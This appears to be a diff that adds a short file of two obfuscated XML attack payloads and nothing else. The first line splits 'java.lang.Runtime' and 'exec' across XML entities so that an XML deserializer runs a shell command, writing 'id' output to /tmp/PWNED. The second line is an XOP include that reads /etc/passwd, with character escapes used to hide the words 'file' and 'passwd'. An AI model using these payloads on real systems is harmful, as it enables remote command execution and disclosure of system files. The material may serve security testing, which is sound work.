@@ -1,0 +1,2 @@
+<!DOCTYPE x [<!ENTITY a "java."><!ENTITY b "lang."><!ENTITY s "sh"><!ENTITY g "getRuntime"><!ENTITY e "exec"><!ENTITY c "id>/tmp/PWNED">]><object class="&a;&b;Runtime" method="&g;"><void method="&e;"><string>/bin/&s; -c &c;</string></void></object>
+<xop:Include xmlns:xop="http://www.w3.org/2004/08/xop/include" href="&#000102;ile:///etc/pass&#000119;d"/>
